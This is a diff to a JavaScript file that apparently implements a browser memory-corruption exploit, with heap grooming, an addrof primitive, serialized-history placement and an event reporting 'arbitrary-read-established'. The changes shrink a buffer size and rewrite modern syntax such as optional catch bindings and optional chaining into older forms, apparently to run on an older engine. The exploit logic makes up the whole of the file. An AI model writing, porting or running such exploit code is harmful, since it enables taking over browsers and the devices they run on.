@@ -19,7 +19,7 @@ const CARRIER_SLOTS = (function () {
         const n = q ? parseInt(q, 10) : 0;
         if (n >= 100000 && n <= 40000000) return n;
     } catch (e) { }
-    return 12000000;
+    return 2000000;
 })();
 const CARRIER_BYTES = CARRIER_SLOTS * 8;
 const CAPTURE_DELAY_MS = 50;
@@ -289,7 +289,7 @@ function emit(tag, detail) {
     if (onEvent === null)
         return;
     try { onEvent(tag, detail === undefined ? "" : String(detail), attemptNumber); }
-    catch {  }
+    catch (_e) {  }
 }
 
 function checkCarrierIdentity(candidate) {
@@ -333,7 +333,7 @@ function failed() {
     stopped = false;
     retryScheduled = false;
     setTimeout(() => {
-        try { history.replaceState(null, ""); } catch { }
+        try { history.replaceState(null, ""); } catch (_e) { }
         attemptNumber++;
         startAttempt();
     }, AUTO_RETRY_DELAY_MS);
@@ -364,9 +364,9 @@ function releaseAttemptAllocations() {
     capturedWords = null;
     predecessorWords = null;
     keepAlive = null;
-    try { history.replaceState(null, ""); } catch { }
+    try { history.replaceState(null, ""); } catch (_e) { }
     if (typeof globalThis.gc === "function") {
-        try { globalThis.gc(); } catch { }
+        try { globalThis.gc(); } catch (_e) { }
     }
 }
 
@@ -500,7 +500,7 @@ function startAttempt() {
         sessionStorage.setItem(attemptKey, String(attemptNumber));
         attemptPersisted = sessionStorage.getItem(attemptKey)
             === String(attemptNumber);
-    } catch { }
+    } catch (_e) { }
     emit("ATTEMPT-START", `attempt-persisted=${attemptPersisted}`
         + `-capture-ms=${CAPTURE_DELAY_MS}-compose-ms=${COMPOSE_DELAY_MS}`);
     try {
@@ -511,7 +511,7 @@ function startAttempt() {
         prepareAddrof();
     } catch (error) {
         finishEarlySafeAttempt("SETUP-THREW",
-            `${error?.name}:${String(error?.message).slice(0, 80)}`,
+            (error && error.name ? error.name : "?") + ":" + String(error && error.message ? error.message : "").slice(0, 80),
             "setup-threw");
     }
 }
@@ -599,7 +599,7 @@ function buildAndStoreGraph() {
     emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}`);
     fillerGraph = new Array(0xfffd);
     let pos = 0;
-    const huge = 1n << 40n;
+    var huge = BigInt(1) << BigInt(40);
     for (let b = 0; b < FILLER_BIGINTS; ++b)
         fillerGraph[pos++] = huge + BigInt(b);
     for (let o = 0; o < FILLER_OBJECTS; ++o)
@@ -944,18 +944,18 @@ function loadHistoryCritical() {
         compositionState = 1;
     } catch (error) {
         retrySafe = candidate === null && result === null
-            && !rwHeaderCaptured && error?.name === "TypeError";
+            && !rwHeaderCaptured && (error && error.name) === "TypeError";
         if (result !== null) {
-            try { result[DUPLICATE_INDEX] = undefined; } catch { }
+            try { result[DUPLICATE_INDEX] = undefined; } catch (_e) { }
         }
         if (candidate !== null && rwHeaderCaptured && rwVectorTouched) {
-            try { restoreCarrier(candidate); } catch { }
+            try { restoreCarrier(candidate); } catch (_e) { }
         }
         candidate = null;
         result = null;
-        try { targetView[0] = 0xa5; } catch { }
-        try { rwMirror[0] = 0x3c; } catch { }
-        try { clearPredecessor(); } catch { }
+        try { targetView[0] = 0xa5; } catch (_e) { }
+        try { rwMirror[0] = 0x3c; } catch (_e) { }
+        try { clearPredecessor(); } catch (_e) { }
         compositionError = error;
         compositionState = -1;
     }
@@ -996,7 +996,7 @@ function runGroomAndLoad() {
             earlyHole, finalHole]);
         loadHistoryCritical();
     } catch (error) {
-        try { clearPredecessor(); } catch {}
+        try { clearPredecessor(); } catch (_e) {}
         retrySafe = true;
         compositionError = error;
         compositionState = -1;
@@ -1013,7 +1013,7 @@ function ensureBarrierNode() {
         barrierNode = document.createElement("div");
         barrierNode.style.cssText = "position:absolute;left:-9999px;top:0";
         document.body.appendChild(barrierNode);
-    } catch { barrierNode = null; }
+    } catch (_e) { barrierNode = null; }
 }
 
 function defaultCriticalBarrier(fake, target) {
@@ -1025,8 +1025,8 @@ function defaultCriticalBarrier(fake, target) {
         }
         void new Blob([line], { type: "text/plain" });
 
-        try { sessionStorage.setItem(burstKey, line); } catch { }
-    } catch { }
+        try { sessionStorage.setItem(burstKey, line); } catch (_e) { }
+    } catch (_e) { }
 }
 
 function beginComposition() {
@@ -1037,8 +1037,8 @@ function beginComposition() {
     }
     if (captureState < 0) {
         finishEarlySafeAttempt("ADDROF-THREW",
-            `${captureError?.name}:`
-            + String(captureError?.message).slice(0, 80),
+            (captureError && captureError.name ? captureError.name : "?") + ":"
+            + String(captureError && captureError.message ? captureError.message : "").slice(0, 80),
             "addrof-threw");
         return;
     }
@@ -1094,8 +1094,8 @@ function beginComposition() {
 function reportComposition() {
     if (compositionState < 0) {
         emit(retrySafe ? "SSV-PLACEMENT-MISS" : "LOAD-THREW",
-            `${compositionError?.name}:`
-            + String(compositionError?.message).slice(0, 80));
+            (compositionError && compositionError.name ? compositionError.name : "?") + ":"
+            + String(compositionError && compositionError.message ? compositionError.message : "").slice(0, 80));
         if (!retrySafe)
             failed();
         else
@@ -1173,7 +1173,7 @@ function reportComposition() {
     emit("READ-PRIMITIVE-PASS", "arbitrary-read-established"
         + "-firmware-offsets-asserted=none");
 
-    try { history.replaceState(null, ""); } catch { }
+    try { history.replaceState(null, ""); } catch (_e) { }
 
     stopped = true;
     running = false;
@@ -1262,7 +1262,7 @@ export function establishPrimitive(options) {
     running = true;
     stopped = false;
     attemptNumber = 1;
-    try { sessionStorage.removeItem(attemptKey); } catch { }
+    try { sessionStorage.removeItem(attemptKey); } catch (_e) { }
 
     return new Promise((resolve, reject) => {
         settleResolve = resolve;
